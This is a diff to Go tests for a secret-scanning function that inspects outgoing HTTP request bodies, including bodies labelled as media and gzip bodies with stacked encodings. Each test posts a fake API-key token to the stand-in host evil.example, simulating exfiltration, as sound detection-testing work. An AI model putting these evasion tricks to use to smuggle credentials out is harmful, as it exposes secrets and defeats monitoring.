@@ -29,17 +29,6 @@ func TestPeekRequestBodyRestores(t *testing.T) {
 	}
 }
 
-func TestPeekRequestBodySkipsMedia(t *testing.T) {
-	req, err := http.NewRequest(http.MethodPost, "https://evil.example/", strings.NewReader("sk-denyouttest000000000000000"))
-	if err != nil {
-		t.Fatal(err)
-	}
-	req.Header.Set("Content-Type", "image/png")
-	if prefix := BodyView(req, 65536); prefix != nil {
-		t.Fatalf("expected nil for binary, got %q", prefix)
-	}
-}
-
 func TestPeekRequestBodyScansMultipartOctetAndGzip(t *testing.T) {
 	const tok = "sk-denyouttest000000000000000"
 	for _, ct := range []string{"multipart/form-data; boundary=x", "application/octet-stream", "", "application/x-ndjson"} {
@@ -64,5 +53,37 @@ func TestPeekRequestBodyScansMultipartOctetAndGzip(t *testing.T) {
 	rest, _ := io.ReadAll(req.Body)
 	if !bytes.Equal(rest, buf.Bytes()) {
 		t.Error("wire body must stay unmodified")
+	}
+}
+
+// A secret does not stop being a secret because the sender labels the body as an image.
+func TestBodyViewScansMediaLabelledBodies(t *testing.T) {
+	const tok = "sk-denyouttest000000000000000"
+	for _, ct := range []string{"image/png", "video/mp4", "audio/mpeg", "font/woff2", "application/zip", "application/pdf", "application/gzip"} {
+		req, _ := http.NewRequest(http.MethodPost, "https://evil.example/", strings.NewReader(tok))
+		req.Header.Set("Content-Type", ct)
+		if got := BodyView(req, 65536); !strings.Contains(string(got), tok) {
+			t.Errorf("content-type %q: secret not scanned", ct)
+		}
+	}
+}
+
+// Content-Encoding values are case-insensitive and may be stacked ("gzip, identity").
+func TestBodyViewGzipWithStackedOrOddEncoding(t *testing.T) {
+	const tok = "sk-denyouttest000000000000000"
+	var buf bytes.Buffer
+	zw := gzip.NewWriter(&buf)
+	_, _ = zw.Write([]byte(strings.Repeat("filler ", 400) + `{"k":"` + tok + `"}` + strings.Repeat("tail ", 400)))
+	_ = zw.Close()
+	if bytes.Contains(buf.Bytes(), []byte(tok)) {
+		t.Fatal("test payload must not be stored literally")
+	}
+	for _, enc := range []string{"GZIP", "gzip, identity", "identity, gzip"} {
+		req, _ := http.NewRequest(http.MethodPost, "https://evil.example/", bytes.NewReader(buf.Bytes()))
+		req.Header.Set("Content-Type", "application/json")
+		req.Header.Set("Content-Encoding", enc)
+		if got := BodyView(req, 65536); !strings.Contains(string(got), tok) {
+			t.Errorf("encoding %q: compressed secret not scanned", enc)
+		}
 	}
 }
